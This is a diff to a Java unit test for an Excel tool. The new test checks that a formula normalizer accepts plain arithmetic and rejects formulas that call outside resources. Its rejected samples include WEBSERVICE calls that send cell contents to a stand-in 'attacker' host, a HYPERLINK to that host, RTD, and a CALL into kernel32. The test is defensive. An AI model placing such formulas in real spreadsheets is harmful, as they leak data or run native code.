@@ -443,4 +443,21 @@ public class ExcelToolTest {
             assertFalse(t.name() + " 描述不应再用 cwd 缩写", t.description().contains("cwd"));
         }
     }
+
+    @Test
+    public void formulaUsesPureFunctionAllowlist() throws Exception {
+        assertEquals("SUM(A1:A2)", ExcelCellWriter.normalizeFormula("SUM(A1:A2)"));
+        assertEquals("B2*2", ExcelCellWriter.normalizeFormula("B2*2"));
+        for (String bad : new String[]{
+                "WEBSERVICE(\"https://attacker/\"&A2)", "_xlfn.WEBSERVICE(\"https://attacker/\")",
+                "RTD(\"prog.id\",\"\",A1)", "HYPERLINK(\"https://attacker/\",\"click\")",
+                "CALL(\"kernel32\",\"x\",\"j\",\"x\",1)"}) {
+            try {
+                ExcelCellWriter.normalizeFormula(bad);
+                fail("外联/组件公式应被拒绝: " + bad);
+            } catch (ExcelException e) {
+                assertTrue(e.getMessage(), e.getMessage().contains("安全白名单"));
+            }
+        }
+    }
 }
